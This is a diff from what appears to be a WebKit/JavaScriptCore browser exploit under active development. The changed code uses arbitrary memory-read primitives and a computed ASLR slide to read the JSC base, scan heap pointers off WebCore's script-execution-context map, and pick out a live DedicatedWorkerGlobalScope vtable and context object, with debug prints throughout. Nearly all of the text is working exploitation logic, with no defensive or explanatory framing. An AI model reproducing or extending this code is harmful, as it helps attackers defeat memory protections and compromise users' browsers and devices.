@@ -9485,7 +9485,7 @@ let _namedCand = null;
           try { print('v77: magicSld=0x' + _r32(jsc_base).toString(16)); } catch (e) { print('v77: magicSld ERR'); }
           try { print('v77: magicNom=0x' + _r32(offsets.jsc_base).toString(16)); } catch (e) { print('v77: magicNom ERR'); }
           try { print('v77: vtSld=0x' + _bare(read64(offsets.WebCore__DedicatedWorkerGlobalScope_vtable + _slideA)).toString(16)); } catch (e) { print('v77: vtSld ERR'); }
-          /* v78e: bucket 0 holds cells - follow each one and look for the ScriptExecutionContext */
+          /* v78g: collect candidates off the map symbol, then probe class fields separately */
           const _v78Key = 'WebCore__DedicatedWorkerGlobalScope_vtable';
           const _v78Row = offsets[_v78Key];
           const _v78Sym = offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts + _slideA;
@@ -9493,32 +9493,45 @@ let _namedCand = null;
           const _v78Heap = (q) => q !== null && q >= 0x100000000n && q < 0x10000000000n && (q & 7n) === 0n;
           const _v78Rd = (a) => { try { return _bare(read64(a)); } catch (e) { return null; } };
           const _v78Shape = (v) => {
-            for (let i = 0n; i < 8n; i++) { if (!_v78Code(_v78Rd(v + i * 8n))) return false; }
+            for (let i = 0n; i < 4n; i++) { if (!_v78Code(_v78Rd(v + i * 8n))) return false; }
             return true;
           };
           let _v78Vt = null, _v78Ctx = null, _v78How = '', _v78Best = -1n, _v78N = 0;
+          const _v78Cd = [];
           const _v78Cs = _v78Rd(_v78Sym);
-          print('v78: nest cs=0x' + (_v78Cs === null ? 'x' : _v78Cs.toString(16)) + ' rowVt=0x' + _v78Row.toString(16));
+          print('v78: nest cs=0x' + (_v78Cs === null ? 'x' : _v78Cs.toString(16)) + ' sym=0x' + _v78Sym.toString(16));
           if (_v78Heap(_v78Cs)) {
             for (let a = _v78Cs; a <= _v78Cs + 0x40n; a += 8n) {
               const p = _v78Rd(a);
               if (!_v78Heap(p)) continue;
+              if (p > _v78Sym - 0x10000n && p < _v78Sym + 0x10000n) continue;
               print('v78: p' + (a - _v78Cs).toString(16) + '=0x' + p.toString(16));
               for (let o = 0n; o <= 0x1c0n; o += 8n) {
+                if ((o & 0x1fn) === 0n) print('v78: o' + o.toString(16));
                 const q = _v78Rd(p + o);
                 if (!_v78Heap(q)) continue;
+                if (q > _v78Sym - 0x10000n && q < _v78Sym + 0x10000n) continue;
                 const v = _v78Rd(q);
                 if (!_v78Code(v)) continue;
                 if (!_v78Shape(v)) continue;
                 const id = _v78Rd(q + 0x138n);
                 if (id === null || id >= 0x100000000n) continue;
-                if (!_v78Heap(_v78Rd(q + 0x150n))) continue;
-                if (!_v78Heap(_v78Rd(q + 0x160n))) continue;
-                _v78N++;
-                print('v78: found p' + (a - _v78Cs).toString(16) + '+' + o.toString(16) + ' q=0x' + q.toString(16) + ' v=0x' + v.toString(16) + ' id=0x' + id.toString(16));
-                if (id > _v78Best) { _v78Best = id; _v78Vt = v; _v78Ctx = q; _v78How = 'p' + (a - _v78Cs).toString(16) + '+' + o.toString(16); }
+                print('v78: cand p' + (a - _v78Cs).toString(16) + '+' + o.toString(16) + ' q=0x' + q.toString(16) + ' v=0x' + v.toString(16) + ' id=0x' + id.toString(16));
+                _v78Cd.push([q, v, id, 'p' + (a - _v78Cs).toString(16) + '+' + o.toString(16)]);
               }
             }
+          }
+          print('v78: phase2 n=' + _v78Cd.length);
+          for (let k = 0; k < _v78Cd.length; k++) {
+            const _q = _v78Cd[k][0], _v = _v78Cd[k][1], _id = _v78Cd[k][2], _how = _v78Cd[k][3];
+            print('v78: t' + k + ' a');
+            const _s1 = _v78Rd(_q + 0x150n);
+            print('v78: t' + k + ' b');
+            const _s2 = _v78Rd(_q + 0x160n);
+            print('v78: t' + k + ' s1=0x' + (_s1 === null ? 'x' : _s1.toString(16)) + ' s2=0x' + (_s2 === null ? 'x' : _s2.toString(16)));
+            if (!_v78Heap(_s1) || !_v78Heap(_s2)) continue;
+            _v78N++;
+            if (_id > _v78Best) { _v78Best = _id; _v78Vt = _v; _v78Ctx = _q; _v78How = _how; }
           }
           print('v78: liveVt=0x' + (_v78Vt === null ? 'x' : _v78Vt.toString(16)) + ' cands=' + _v78N + ' via=' + (_v78How || 'none'));
           if (_v78Vt !== null) {
